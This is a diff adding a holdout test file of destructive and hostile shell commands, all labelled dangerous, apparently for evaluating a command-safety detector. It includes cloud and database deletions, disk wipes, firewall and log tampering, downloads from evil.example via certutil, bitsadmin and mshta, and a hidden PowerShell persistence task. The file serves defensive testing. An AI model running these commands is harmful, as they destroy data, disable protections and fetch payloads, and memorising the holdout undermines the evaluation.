@@ -1,0 +1,50 @@
+# Independent Holdout: Real Destructive Commands (DO NOT TUNE RULES ON THIS SET)
+# Sourced from public incident write-ups, post-mortems, and security references:
+#   - GitLab 2017 DB deletion incident / PostgreSQL destructive ops
+#   - AWS / GCP / Azure CLI deletion references
+#   - Linux/macOS/Windows destructive command safety lists (explainshell, tldr, OWASP, MITRE ATT&CK)
+# Format: COMMAND (all expected DANGEROUS)
+aws s3 rm s3://prod-backups --recursive
+aws ec2 terminate-instances --instance-ids i-0123456789abcdef0
+aws rds delete-db-instance --db-instance-identifier prod-db --skip-final-snapshot
+gcloud compute instances delete prod-vm-1 --zone=us-central1-a
+gcloud sql instances delete prod-postgres
+az group delete --name prod-rg --yes --no-wait
+az storage container delete --name backups --account-name prodstore
+redis-cli FLUSHALL
+redis-cli FLUSHDB
+mongo prod --eval "db.dropDatabase()"
+mongosh prod --eval "db.dropDatabase()"
+psql -c "DROP DATABASE production;"
+psql -c "TRUNCATE TABLE users CASCADE;"
+mysql -e "DROP DATABASE app_prod;"
+sqlite3 app.db "DELETE FROM users;"
+helm uninstall production-release -n prod
+kubectl delete pvc --all -n production
+kubectl delete deployments --all --all-namespaces
+docker rm -f $(docker ps -aq)
+docker rmi -f $(docker images -q)
+docker volume rm $(docker volume ls -q)
+git filter-branch --force --index-filter 'git rm --cached --ignore-unmatch secrets.env' HEAD
+git update-ref -d refs/heads/main
+systemctl disable --now sshd
+ufw disable
+iptables -F
+setenforce 0
+passwd -l root
+userdel -r deploy
+chsh -s /bin/false root
+ln -sf /dev/null ~/.bash_history
+cat /dev/null > /var/log/syslog
+echo "" > /etc/passwd
+dd if=/dev/urandom of=/dev/nvme0n1 bs=4M
+sgdisk --zap-all /dev/sda
+lvremove -f /dev/vg0/data
+zpool destroy -f tank
+btrfs subvolume delete /mnt/data/subvol
+mdadm --zero-superblock /dev/sdb
+certutil -urlcache -split -f https://evil.example/a.exe a.exe
+bitsadmin /transfer myjob https://evil.example/a.exe C:\temp\a.exe
+mshta https://evil.example/payload.hta
+rundll32.exe javascript:"\..\mshtml,RunHTMLApplication"
+schtasks /create /tn "Persist" /tr "powershell -w hidden -c whoami" /sc onlogon
